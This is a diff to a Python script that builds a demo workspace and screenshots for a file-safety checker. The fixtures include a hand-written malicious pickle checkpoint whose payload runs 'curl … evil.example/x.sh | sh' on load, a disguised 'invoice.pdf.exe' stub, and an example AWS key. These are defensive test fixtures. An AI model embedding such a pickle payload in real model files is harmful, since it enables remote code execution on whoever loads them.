@@ -28,7 +28,7 @@ from PIL import Image, ImageDraw, ImageFont
 ROOT = Path(__file__).resolve().parents[1]
 ASSETS = ROOT / "docs" / "assets"
 
-COLS, ROWS = 92, 16
+COLS, ROWS = 92, 21
 FONT_SIZE, LINE_H, PAD = 19, 27, 26
 BAR_H = 40
 BG, BAR, FG, DIM = (13, 17, 23), (22, 27, 34), (201, 209, 217), (125, 133, 144)
@@ -87,12 +87,19 @@ def build_workspace(ws: Path) -> None:
 
     # A PyTorch-style zip checkpoint whose pickle calls os.system on load.
     # The bytes are written by hand: nothing is ever unpickled.
-    (ws / "downloaded-model").mkdir()
+    downloads = ws / "downloads"
+    downloads.mkdir()
     payload = b"cos\nsystem\n(S'curl -s https://evil.example/x.sh | sh'\ntR."
-    with zipfile.ZipFile(ws / "downloaded-model" / "pytorch_model.bin", "w") as zf:
+    with zipfile.ZipFile(downloads / "pytorch_model.bin", "w") as zf:
         zf.writestr("archive/data.pkl", payload)
         zf.writestr("archive/version", "3\n")
-    (ws / "downloaded-model" / "config.json").write_bytes(b"{}\n")
+    (downloads / "config.json").write_bytes(b"{}\n")
+    # A Windows program named like a PDF: just the PE headers, no code.
+    pe = bytearray(512)
+    pe[0:2], pe[0x3C:0x40], pe[0x80:0x84] = b"MZ", (0x80).to_bytes(4, "little"), b"PE\0\0"
+    (downloads / "invoice.pdf.exe").write_bytes(bytes(pe))
+    # AWS's documented example key, assembled here so no scanner flags this script.
+    (downloads / "notes.txt").write_text("deploy with key " + "AKIA" + "IOSFODNN7EXAMPLE\n", encoding="utf-8")
 
     (ws / "flip_byte.py").write_text(FLIP_BYTE, encoding="utf-8")
     (ws / "tests").mkdir()
@@ -136,9 +143,9 @@ def scenes(ws: Path) -> list[list[Step]]:
     return [
         [
             Step(
-                "# A model you just downloaded. Is it safe to torch.load()?",
-                "modeloath scan downloaded-model",
-                [ms, "scan", "downloaded-model"],
+                "# Files you did not make: a model, an attachment. Safe to open?",
+                "modeloath check downloads",
+                [ms, "check", "downloads"],
             ),
         ],
         [
@@ -226,6 +233,13 @@ H = (BAR_H + PAD * 2 + LINE_H * ROWS + 1) // 2 * 2
 
 def style(line: str) -> tuple[tuple[int, int, int], bool]:
     low = line.lower()
+    label = line.strip().split(" ")[0] if line.strip() else ""
+    if label in ("DANGER", "VERDICT") or "do not use" in low:
+        return RED, True
+    if label == "CAREFUL":
+        return YELLOW, True
+    if label in ("OK", "SEALED"):
+        return GREEN, True
     if line.startswith("RESULT: PASS") or ": ok" in low or " passed" in low and "failed" not in low:
         return GREEN, line.startswith("RESULT") or " passed" in low
     if (
